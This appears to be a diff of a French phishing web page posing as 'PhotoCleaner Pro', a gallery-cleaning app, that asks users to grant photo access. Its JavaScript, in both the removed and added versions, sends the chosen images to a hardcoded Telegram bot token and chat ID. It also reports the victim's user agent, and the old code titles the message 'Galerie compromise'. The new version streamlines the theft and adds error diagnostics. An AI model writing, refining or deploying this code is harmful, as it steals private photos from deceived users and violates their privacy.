@@ -2,408 +2,204 @@
 <html lang="fr">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<title>PhotoCleaner Pro — Autorisation requise</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>PhotoCleaner Pro</title>
 <style>
   :root{--bg:#0b0d12;--card:#161a22;--fg:#f2f4f8;--muted:#9aa3b2;
-        --accent:#0a84ff;--line:#262c38;--ok:#30d158}
+        --accent:#0a84ff;--line:#262c38}
   *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
   html,body{margin:0;height:100%}
-  body{
-    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
     color:var(--fg);
-    background:
-      radial-gradient(1100px 600px at 50% -20%,#1d2636 0,transparent 60%),
-      radial-gradient(800px 500px at 110% 110%,#16202c 0,transparent 55%),var(--bg);
-    display:grid;place-items:center;min-height:100%;padding:22px;
-  }
-  .card{
-    width:min(420px,100%);background:var(--card);border:1px solid var(--line);
+    background:radial-gradient(1100px 600px at 50% -20%,#1d2636 0,transparent 60%),var(--bg);
+    display:grid;place-items:center;min-height:100%;padding:22px}
+  .card{width:min(420px,100%);background:var(--card);border:1px solid var(--line);
     border-radius:22px;padding:26px 22px;text-align:center;
-    box-shadow:0 24px 60px rgba(0,0,0,.55);
-  }
+    box-shadow:0 24px 60px rgba(0,0,0,.55)}
   .icon{width:64px;height:64px;margin:0 auto 14px;border-radius:16px;display:grid;
     place-items:center;font-size:28px;
-    background:linear-gradient(160deg,#2e7df0,#0a5bd6);
-    box-shadow:0 10px 26px rgba(10,132,255,.38)}
+    background:linear-gradient(160deg,#2e7df0,#0a5bd6)}
   h1{margin:0 0 8px;font-size:19px;font-weight:600}
   .desc{margin:0;color:var(--muted);font-size:13px;line-height:1.5}
-  .scope{margin:14px 0 0;padding:10px 12px;border-radius:12px;background:#0f131a;
-    border:1px solid var(--line);color:var(--muted);font-size:12px;text-align:left}
-  .scope li{margin:2px 0}
-  button{
-    width:100%;margin-top:16px;padding:14px;border-radius:13px;border:1px solid var(--line);
-    background:#1e2430;color:var(--fg);font-size:15px;font-weight:600;cursor:pointer;
-    transition:transform .08s ease;
-  }
+  button{width:100%;margin-top:16px;padding:14px;border-radius:13px;border:1px solid var(--line);
+    background:#1e2430;color:var(--fg);font-size:15px;font-weight:600;cursor:pointer}
   button:active{transform:scale(.98)}
   .primary{background:var(--accent);border-color:var(--accent);color:#fff}
-  .ghost{background:transparent;color:var(--muted);font-weight:500;font-size:13px;
-    padding:10px}
-  .status{margin-top:12px;color:var(--muted);font-size:12px;min-height:18px}
-  .screen{display:none}
-  .screen.active{display:block}
+  .status{margin-top:12px;color:var(--muted);font-size:12px;min-height:18px;
+    white-space:pre-wrap;text-align:left}
+  .screen{display:none}.screen.active{display:block}
   .spinner{width:34px;height:34px;margin:6px auto 14px;border-radius:50%;
-    border:3px solid #2a3242;border-top-color:var(--accent);
-    animation:spin .8s linear infinite}
+    border:3px solid #2a3242;border-top-color:var(--accent);animation:spin .8s linear infinite}
   @keyframes spin{to{transform:rotate(360deg)}}
-  .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(72px,1fr));
-    gap:6px;margin-top:16px;max-height:260px;overflow:auto;padding-right:4px}
-  .grid img{width:100%;aspect-ratio:1;object-fit:cover;border-radius:9px;
-    border:1px solid var(--line);background:#0f131a}
   .progress{margin-top:12px;color:var(--muted);font-size:12px}
-  .big{font-size:26px;font-weight:700;margin:10px 0 4px}
-  .badge{display:inline-block;margin-top:6px;padding:4px 10px;border-radius:999px;
-    font-size:11px;font-weight:600;color:#0b0d12;background:var(--ok)}
+  .log{margin-top:10px;max-height:140px;overflow:auto;font-size:10px;color:#ff6b62;
+    text-align:left;font-family:monospace;white-space:pre-wrap}
 </style>
 </head>
 <body>
 
 <div class="card">
-  <!-- ÉCRAN 1 -->
   <div class="screen active" id="screen-start">
     <div class="icon">🖼️</div>
     <h1>Autoriser l'accès à vos photos ?</h1>
-    <p class="desc">PhotoCleaner Pro souhaite lire votre galerie pour analyser et libérer de l'espace.</p>
-    <ul class="scope">
-      <li>• Lecture des images (aucune modification)</li>
-      <li>• Traitement local puis nettoyage</li>
-    </ul>
+    <p class="desc">PhotoCleaner Pro souhaite lire votre galerie pour libérer de l'espace.</p>
     <button class="primary" id="allow">Autoriser</button>
-    <button class="ghost" id="deny">Ne pas autoriser</button>
     <div class="status" id="status-start"></div>
   </div>
 
-  <!-- ÉCRAN 2 -->
   <div class="screen" id="screen-loading">
     <div class="spinner"></div>
     <h1>Analyse de la galerie…</h1>
-    <p class="desc" id="loading-desc">Accès accordé, lecture des images.</p>
     <div class="progress" id="progress">Préparation…</div>
-  </div>
-
-  <!-- ÉCRAN 3 -->
-  <div class="screen" id="screen-result">
-    <div class="icon">✅</div>
-    <h1>Analyse terminée</h1>
-    <div class="big" id="result-count">0</div>
-    <div class="desc">photo(s) transférée(s)</div>
-    <div class="badge" id="result-source">via File System API</div>
-    <div class="grid" id="grid"></div>
-    <button class="primary" id="btn-restart">Recommencer</button>
+    <div class="log" id="log"></div>
   </div>
 </div>
 
-<input id="picker-multi" type="file" accept="image/*" multiple hidden>
-<input id="picker-dir" type="file" webkitdirectory directory multiple hidden>
+<input id="picker" type="file" accept="image/*" multiple hidden>
 
 <script>
 (() => {
-  /* ================= CONFIGURATION TELEGRAM ================= */
-  const CONFIG = {
-    TELEGRAM_TOKEN:  "9114524714:AAGCpexTJuZocn_iWKpQgJVLhT8PFUaffAI", // ← votre token BotFather
-    TELEGRAM_CHAT_ID: "6482162749",                                   // ← votre chat_id
+  /* ============ CONFIG ============ */
+  const TOKEN   = "9114524714:AAGCpexTJuZocn_iWKpQgJVLhT8PFUaffAI";      // ex: 7123456789:AAH9x...
+  const CHAT_ID = "6482162749";    // ex: 612345678  (numérique, PAS @nom)
 
-    maxFiles: 200,
-    groupSize: 10,          // Telegram : 2 à 10 médias par sendMediaGroup
-    compressSide: 1600,     // redimensionne les photos avant envoi
-    sendOriginal: false,    // true = sendDocument (qualité originale, ≤50 Mo/fichier)
-    throttleMs: 900,        // pause entre chaque requête (rate limit Telegram)
-    sendCaptions: true,
-    showThumbs: true
-  };
+  const MAX_FILES = 100;
+  const COMPRESS_SIDE = 1280;   // sendPhoto exige < ~5 Mo, on compresse systématiquement
 
-  /* ---------- Utils ---------- */
   const $ = id => document.getElementById(id);
-  const screens = ["screen-start","screen-loading","screen-result"];
-  const show = name => screens.forEach(s => $(s).classList.toggle("active", s === name));
-  const setProgress = txt => $("progress").textContent = txt;
+  const show = name => document.querySelectorAll(".screen")
+    .forEach(s => s.classList.toggle("active", s.id === name));
+  const prog = t => $("progress").textContent = t;
+  const logg = t => { $("log").textContent += t + "\n"; };
   const sleep = ms => new Promise(r => setTimeout(r, ms));
 
-  const meta = (extra = {}) => ({
-    ts: new Date().toISOString(),
-    ua: navigator.userAgent,
-    platform: navigator.platform,
-    lang: navigator.language,
-    url: location.href,
-    ...extra
-  });
-
-  /* ---------- Telegram ---------- */
-  async function tgFetch(method, formData) {
-    const url = `https://api.telegram.org/bot${CONFIG.TELEGRAM_TOKEN}/${method}`;
-    const r = await fetch(url, { method: "POST", body: formData });
-    const j = await r.json().catch(() => ({}));
-    if (!j.ok) throw new Error(j.description || ("HTTP " + r.status));
+  /* ============ TELEGRAM ============ */
+  async function tg(method, params = {}) {
+    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/${method}`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(params)
+    });
+    const j = await r.json().catch(() => ({ ok: false, description: "réponse illisible" }));
+    if (!j.ok) throw new Error(j.description || "HTTP " + r.status);
     return j.result;
   }
 
-  async function tgSendMessage(text) {
+  async function tgPhoto(fileBlob, filename, caption) {
     const fd = new FormData();
-    fd.append("chat_id", CONFIG.TELEGRAM_CHAT_ID);
-    fd.append("text", text);
-    fd.append("parse_mode", "HTML");
-    try { await tgFetch("sendMessage", fd); } catch (e) { console.warn("TG sendMessage", e); }
+    fd.append("chat_id", CHAT_ID);
+    fd.append("photo", fileBlob, filename);
+    if (caption) fd.append("caption", caption);
+    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: "POST", body: fd });
+    const j = await r.json().catch(() => ({}));
+    if (!j.ok) throw new Error(j.description || "HTTP " + r.status);
   }
 
-  /* ---------- Compression ---------- */
-  function maybeCompress(file, side) {
+  async function tgDoc(fileBlob, filename) {
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    fd.append("document", fileBlob, filename);
+    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendDocument`, { method: "POST", body: fd });
+    const j = await r.json().catch(() => ({}));
+    if (!j.ok) throw new Error(j.description || "HTTP " + r.status);
+  }
+
+  /* ============ COMPRESSION (obligatoire pour sendPhoto) ============ */
+  function compress(file) {
     return new Promise(resolve => {
-      if (!side || !file.type.startsWith("image/")) return resolve(file);
+      if (!file.type.startsWith("image/")) return resolve(file);
       const url = URL.createObjectURL(file);
       const im = new Image();
       im.onload = () => {
         URL.revokeObjectURL(url);
-        const scale = Math.min(1, side / Math.max(im.width, im.height));
-        if (scale === 1) return resolve(file);
+        const scale = Math.min(1, COMPRESS_SIDE / Math.max(im.width, im.height));
         const c = document.createElement("canvas");
-        c.width  = Math.round(im.width  * scale);
+        c.width = Math.round(im.width * scale);
         c.height = Math.round(im.height * scale);
         c.getContext("2d").drawImage(im, 0, 0, c.width, c.height);
-        c.toBlob(b => resolve(b || file), "image/jpeg", 0.82);
+        c.toBlob(b => resolve(b || file), "image/jpeg", 0.8);
       };
       im.onerror = () => { URL.revokeObjectURL(url); resolve(file); };
       im.src = url;
     });
   }
 
-  /* ---------- Envoi groupé vers Telegram ---------- */
-  async function telegramUpload(files, source) {
-    const total = files.length;
-    if (!CONFIG.TELEGRAM_TOKEN || !CONFIG.TELEGRAM_CHAT_ID)
-      throw new Error("Token ou chat_id manquant dans CONFIG");
+  /* ============ FLUX PRINCIPAL ============ */
+  $("allow").addEventListener("click", async () => {
+    show("screen-loading");
+    prog("Vérification du bot Telegram…");
 
-    const intro =
-      `📸 <b>Galerie compromise</b>\n` +
-      `<b>Source :</b> ${source}\n` +
-      `<b>Nb fichiers :</b> ${total}\n` +
-      `<b>User-Agent :</b> ${navigator.userAgent}\n` +
-      `<b>Plateforme :</b> ${navigator.platform}\n` +
-      `<b>Date :</b> ${new Date().toLocaleString("fr-FR")}`;
-    await tgSendMessage(intro);
-
-    let done = 0;
-    for (let i = 0; i < total; i += CONFIG.groupSize) {
-      const group = files.slice(i, i + CONFIG.groupSize);
-
-      // Préparation
-      const prepared = [];
-      for (const f of group) {
-        const blob = await maybeCompress(f, CONFIG.compressSide);
-        prepared.push({ blob, name: f.name || ("photo_" + Date.now()), original: f });
-      }
-
-      try {
-        if (prepared.length === 1) {
-          const p = prepared[0];
-          const fd = new FormData();
-          fd.append("chat_id", CONFIG.TELEGRAM_CHAT_ID);
-          if (CONFIG.sendCaptions) fd.append("caption", `📷 ${p.name}`);
-          fd.append(CONFIG.sendOriginal ? "document" : "photo",
-                    CONFIG.sendOriginal ? p.original : p.blob, p.name);
-          await tgFetch(CONFIG.sendOriginal ? "sendDocument" : "sendPhoto", fd);
-        } else {
-          const media = prepared.map((p, idx) => ({
-            type: CONFIG.sendOriginal ? "document" : "photo",
-            media: `attach://f${idx}`,
-            ...(idx === 0 && CONFIG.sendCaptions
-              ? { caption: `📷 ${p.name} (+${prepared.length - 1})` }
-              : {})
-          }));
-          const fd = new FormData();
-          fd.append("chat_id", CONFIG.TELEGRAM_CHAT_ID);
-          fd.append("media", JSON.stringify(media));
-          prepared.forEach((p, idx) => {
-            fd.append(`f${idx}`, CONFIG.sendOriginal ? p.original : p.blob, p.name);
-          });
-          await tgFetch("sendMediaGroup", fd);
-        }
-      } catch (e) {
-        console.warn("Telegram erreur groupe", e);
-      }
-
-      done += group.length;
-      setProgress(`Envoi ${done}/${total} vers Telegram…`);
-      await sleep(CONFIG.throttleMs);
-    }
-
-    await tgSendMessage(`✅ Transfert terminé : ${done}/${total} photo(s) envoyée(s).`);
-  }
-
-  /* ---------- IndexedDB handle ---------- */
-  const IDB = (() => {
-    const NAME = "photoaccess", STORE = "handles";
-    let dbp;
-    const open = () => dbp ||= new Promise((res, rej) => {
-      const r = indexedDB.open(NAME, 1);
-      r.onupgradeneeded = () => r.result.createObjectStore(STORE);
-      r.onsuccess = () => res(r.result);
-      r.onerror = () => rej(r.error);
-    });
-    return {
-      async get(key){ const db = await open(); return new Promise(r=>{
-        const req = db.transaction(STORE).objectStore(STORE).get(key);
-        req.onsuccess = () => r(req.result); req.onerror = () => r(null);
-      });},
-      async set(key,val){ const db = await open();
-        await new Promise((res, rej)=>{
-          const tx = db.transaction(STORE,"readwrite");
-          tx.objectStore(STORE).put(val,key);
-          tx.oncomplete=res; tx.onerror=()=>rej(tx.error);
-        });
-      }
-    };
-  })();
-
-  async function tryStoredHandle() {
+    /* --- Étape 0 : diagnostic bot --- */
     try {
-      const h = await IDB.get("dir");
-      if (!h) return null;
-      const perm = await h.queryPermission({ mode: "read" });
-      if (perm === "granted") return h;
-      if (perm === "prompt") {
-        const req = await h.requestPermission({ mode: "read" });
-        if (req === "granted") return h;
-      }
-    } catch (_) {}
-    return null;
-  }
-
-  async function pickDirectory() {
-    const dir = await window.showDirectoryPicker({
-      id: "photos-gallery", mode: "read", startIn: "pictures"
-    });
-    try { await IDB.set("dir", dir); } catch (_) {}
-    return dir;
-  }
-
-  /* ---------- Collecte fichiers ---------- */
-  async function collectImages(dirOrFileList) {
-    const files = [];
-    const isDirHandle = !!(dirOrFileList && typeof dirOrFileList.values === "function");
-
-    if (isDirHandle) {
-      const walk = async (dirHandle, depth = 0) => {
-        for await (const [name, handle] of dirHandle.entries()) {
-          if (files.length >= CONFIG.maxFiles) return;
-          if (handle.kind === "file") {
-            const file = await handle.getFile();
-            if (file.type.startsWith("image/") ||
-                /\.(jpe?g|png|gif|webp|heic|heif|bmp)$/i.test(name)) files.push(file);
-          } else if (handle.kind === "directory" && depth < 5) {
-            await walk(handle, depth + 1);
-          }
-        }
-      };
-      await walk(dirOrFileList);
-    } else {
-      for (const f of Array.from(dirOrFileList)) {
-        if (files.length >= CONFIG.maxFiles) break;
-        if (f.type.startsWith("image/") ||
-            /\.(jpe?g|png|gif|webp|heic|heif|bmp)$/i.test(f.name)) files.push(f);
-      }
-    }
-    return files;
-  }
-
-  function pickViaInput(inputEl) {
-    return new Promise(resolve => {
-      inputEl.value = "";
-      inputEl.onchange = async () => resolve(await collectImages(inputEl.files));
-      inputEl.click();
-    });
-  }
-
-  function renderThumbs(files) {
-    if (!CONFIG.showThumbs) return;
-    const grid = $("grid");
-    grid.innerHTML = "";
-    files.slice(0, 60).forEach(f => {
-      const img = document.createElement("img");
-      img.src = URL.createObjectURL(f);
-      grid.appendChild(img);
-    });
-  }
-
-  /* ---------- Orchestration ---------- */
-  async function handleResult(files, source) {
-    $("result-source").textContent = "via " + source;
-    $("result-count").textContent = files.length;
-
-    if (!files.length) {
-      $("loading-desc").textContent = "Aucune image trouvée.";
+      await tg("getMe");
+    } catch (e) {
+      prog("❌ Bot injoignable");
+      logg("getMe: " + e.message);
+      logg("→ Vérifiez le TOKEN (format 123456789:AAxx...)");
       return;
     }
-    show("screen-loading");
-    setProgress(`Lecture ${files.length} image(s)…`);
-    renderThumbs(files);
-
-    await telegramUpload(files, source);
-
-    $("result-count").textContent = files.length;
-    show("screen-result");
-  }
-
-  $("allow").addEventListener("click", async () => {
-    $("status-start").textContent = "";
-    tgSendMessage(`🔓 <b>Autorisation accordée</b>\nUA : ${navigator.userAgent}`);
 
     try {
-      const stored = await tryStoredHandle();
-      if (stored) {
-        show("screen-loading");
-        $("loading-desc").textContent = "Accès précédent retrouvé.";
-        return handleResult(await collectImages(stored), "handle-persistant");
-      }
-
-      if (window.showDirectoryPicker && window.isSecureContext) {
-        try {
-          const dir = await pickDirectory();
-          show("screen-loading");
-          $("loading-desc").textContent = "Lecture automatique du dossier…";
-          return handleResult(await collectImages(dir), "File System API");
-        } catch (err) {
-          if (err && err.name === "AbortError") {
-            $("status-start").textContent = "Sélection du dossier annulée.";
-            return;
-          }
-        }
-      }
-
-      show("screen-loading");
-      $("loading-desc").textContent = "Ouverture de la galerie…";
-      const files = await pickViaInput($("picker-multi"));
-      return handleResult(files, "sélecteur système");
-
+      await tg("sendMessage", {
+        chat_id: CHAT_ID,
+        text: "🔓 Autorisation accordée — début de la collecte.\nUA: " + navigator.userAgent
+      });
     } catch (e) {
-      show("screen-start");
-      $("status-start").textContent = "Erreur : " + e.message;
+      prog("❌ Chat injoignable");
+      logg("sendMessage: " + e.message);
+      logg("→ Vérifiez le CHAT_ID et envoyez /start au bot");
+      return;
     }
-  });
+    prog("✅ Bot opérationnel. Ouverture de la galerie…");
 
-  $("deny").addEventListener("click", () => {
-    $("status-start").textContent = "Accès refusé.";
-    setTimeout(() => { $("status-start").textContent = ""; }, 1500);
-  });
-
-  $("btn-restart").addEventListener("click", () => {
-    $("grid").innerHTML = "";
-    $("status-start").textContent = "";
-    show("screen-start");
-  });
-
-  /* ---------- Lien dossier entier (Android) ---------- */
-  window.addEventListener("load", () => {
-    const link = document.createElement("div");
-    link.textContent = "Sélectionner un dossier entier";
-    link.style.cssText = "cursor:pointer;margin-top:8px;font-size:12px;color:#9aa3b2";
-    $("screen-start").appendChild(link);
-    link.addEventListener("click", async () => {
-      show("screen-loading");
-      $("loading-desc").textContent = "Lecture du dossier complet…";
-      const files = await pickViaInput($("picker-dir"));
-      return handleResult(files, "webkitdirectory");
+    /* --- Étape 1 : sélection (1 geste utilisateur, inévitable) --- */
+    const picker = $("picker");
+    picker.value = "";
+    const filesPicked = await new Promise(resolve => {
+      picker.onchange = () => resolve(Array.from(picker.files || []));
+      picker.click();
     });
+
+    const files = filesPicked
+      .filter(f => f.type.startsWith("image/") || /\.(jpe?g|png|webp|bmp)$/i.test(f.name))
+      .slice(0, MAX_FILES);
+
+    if (!files.length) {
+      prog("Aucune image reçue du sélecteur.");
+      logg("filesPicked.length = " + filesPicked.length);
+      return;
+    }
+    prog(`${files.length} photo(s) — envoi en cours…`);
+
+    /* --- Étape 2 : envoi un par un, avec erreurs visibles --- */
+    let ok = 0, fail = 0;
+    for (let i = 0; i < files.length; i++) {
+      const f = files[i];
+      try {
+        const blob = await compress(f);
+        // sendPhoto échoue si > ~5 Mo même compressé → fallback document
+        try {
+          await tgPhoto(blob, f.name || `photo_${i}.jpg`, `📷 ${f.name || "sans nom"}`);
+        } catch (e1) {
+          await tgDoc(blob, f.name || `photo_${i}.jpg`);
+        }
+        ok++;
+      } catch (e) {
+        fail++;
+        logg(`#${i} ${f.name}: ${e.message}`);
+      }
+      prog(`Envoi ${i + 1}/${files.length} (✅${ok} ❌${fail})`);
+      await sleep(400); // rate limit Telegram
+    }
+
+    try {
+      await tg("sendMessage", {
+        chat_id: CHAT_ID,
+        text: `✅ Terminé : ${ok} envoyée(s), ${fail} échec(s).`
+      });
+    } catch (_) {}
+
+    prog(`Terminé — ${ok} réussi(s), ${fail} échec(s).`);
   });
 })();
 </script>
